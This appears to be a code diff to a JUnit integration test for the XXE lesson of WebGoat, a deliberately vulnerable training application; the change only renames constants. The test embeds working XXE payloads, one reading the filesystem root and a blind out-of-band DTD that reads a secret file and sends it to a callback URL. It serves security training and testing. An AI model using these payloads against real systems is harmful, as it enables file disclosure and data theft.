@@ -14,20 +14,20 @@ import org.junit.jupiter.api.Test;
 public class XXEIntegrationTest extends IntegrationTest {
 
   // Windows runners can use a working drive other than the Windows system drive.
-  private static final String rootUri =
+  private static final String ROOT_URI =
       SystemUtils.IS_OS_WINDOWS
           ? Path.of(System.getenv("SystemRoot")).getRoot().toUri().toString()
           : "file:///";
 
-  private static final String directoryListing =
+  private static final String DIRECTORY_LISTING =
       """
 <?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE user [<!ENTITY xxe SYSTEM "%s">]><comment><text>&xxe;test</text></comment>
-""".formatted(rootUri);
-  private static final String dtd7 =
+""".formatted(ROOT_URI);
+  private static final String DTD7 =
       """
 <?xml version="1.0" encoding="UTF-8"?><!ENTITY % file SYSTEM "file:SECRET"><!ENTITY % all "<!ENTITY send SYSTEM 'WEBWOLFURL?text=%file;'>">%all;
 """;
-  private static final String xxe7 =
+  private static final String XXE7 =
       """
 <?xml version="1.0" encoding="UTF-8"?><!DOCTYPE comment [<!ENTITY % remote SYSTEM "WEBWOLFURL/USERNAME/blind.dtd">%remote;]><comment><text>test&send;</text></comment>
 """;
@@ -66,7 +66,7 @@ public class XXEIntegrationTest extends IntegrationTest {
   private String getSecret() {
     String secretFile = webGoatHomeDirectory.concat("/XXE/" + getUser() + "/secret.txt");
     String webWolfCallback = webWolfUrlConfig.url("landing");
-    String dtd7String = dtd7.replace("WEBWOLFURL", webWolfCallback).replace("SECRET", secretFile);
+    String dtd7String = DTD7.replace("WEBWOLFURL", webWolfCallback).replace("SECRET", secretFile);
 
     // upload DTD
     RestAssured.given()
@@ -83,7 +83,7 @@ public class XXEIntegrationTest extends IntegrationTest {
 
     // upload attack
     String xxe7String =
-        xxe7.replace("WEBWOLFURL", webWolfUrlConfig.url("files"))
+        XXE7.replace("WEBWOLFURL", webWolfUrlConfig.url("files"))
             .replace("USERNAME", this.getUser());
       checkAssignment(webGoatUrlConfig.url("xxe/blind"), ContentType.XML, xxe7String, false);
 
@@ -113,8 +113,8 @@ public class XXEIntegrationTest extends IntegrationTest {
   public void runTests() throws IOException {
     startLesson("XXE", true);
     webGoatHomeDirectory = webGoatServerDirectory();
-    checkAssignment(webGoatUrlConfig.url("xxe/simple"), ContentType.XML, directoryListing, true);
-    checkAssignment(webGoatUrlConfig.url("xxe/content-type"), ContentType.XML, directoryListing, true);
+    checkAssignment(webGoatUrlConfig.url("xxe/simple"), ContentType.XML, DIRECTORY_LISTING, true);
+    checkAssignment(webGoatUrlConfig.url("xxe/content-type"), ContentType.XML, DIRECTORY_LISTING, true);
       checkAssignment(
               webGoatUrlConfig.url("xxe/blind"),
         ContentType.XML,
